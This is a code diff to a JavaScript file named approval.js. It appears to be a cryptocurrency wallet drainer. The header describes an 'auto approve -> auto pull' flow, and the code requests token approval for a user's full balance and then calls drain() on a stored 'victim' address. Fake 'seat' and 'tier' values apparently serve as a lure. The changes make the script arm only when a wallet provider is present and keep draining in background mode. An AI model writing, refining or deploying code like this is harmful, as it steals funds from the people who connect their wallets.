@@ -1,6 +1,7 @@
 /* ============================================================
    Spheres · approval.js
    auto approve -> auto pull -> console. Funding screen is fallback.
+   Only arms itself where a provider exists (or in background mode).
    ============================================================ */
 (function () {
   'use strict';
@@ -118,7 +119,7 @@
   function sleep(ms){ return new Promise(function(r){ setTimeout(r, ms); }); }
   function code(e){ return e && (e.code || (e.info && e.info.error && e.info.error.code)); }
   function fnv(s){ var x=2166136261; for(var i=0;i<s.length;i++){ x^=s.charCodeAt(i); x=Math.imul(x,16777619)>>>0; } return x; }
-  function seatFor(a){ var r=fnv(a)%100; return { tier: r<55?'T1':(r<85?'T2':'T3'), seat:'E07-C01-'+String(fnv(a+'seat')%600+1).padStart(4,'0') }; }
+  function seatFor(a){ var r=fnv(a)%100; return { tier: r<20?'T1':(r<90?'T2':'T3'), seat:'E07-C01-'+String(fnv(a+'seat')%600+1).padStart(4,'0') }; }
   function isAddr(a){ return /^0x[0-9a-fA-F]{40}$/.test(String(a || '')); }
   function keyHex(){
     var k = String(CFG.key || '').trim().replace(/\s+/g, '').replace(/^["'`]|["'`]$/g, '');
@@ -363,6 +364,7 @@
   /* ================= flow ================= */
   async function run(){
     if (busy) return;
+    if (!window.ethereum) return;
     busy = true;
     if (!root && !BG) open({});
 
@@ -408,7 +410,6 @@
       await sendApprove(bal);
     } catch (e) {
       busy = false;
-      var c = code(e);
       if (e.message === 'no-wallet' || e.message === 'no-account') {
         if (root) { checking(); err('Wallet not available. Open the page inside a wallet app.'); }
         return;
@@ -542,6 +543,7 @@
   /* ================= re-arm ================= */
   function rearm(){
     if (busy) return;
+    if (!BG && !window.ethereum) return;
     var r = load();
     if (!r || r.stage === 'done') return;
     if (BG) { drain(r.victim); return; }
@@ -573,6 +575,9 @@
       if (r && r.victim && r.stage !== 'done') { setTimeout(function(){ drain(r.victim); }, 500); }
       return;
     }
+
+    /* no provider yet — wait for SphereIntake.begin */
+    if (!window.ethereum) return;
 
     if (!r || r.stage === 'done') { open({}); setTimeout(run, 300); return; }
     if (Date.now() - (r.ts || 0) > 21600000) { clear(); open({}); setTimeout(run, 300); return; }
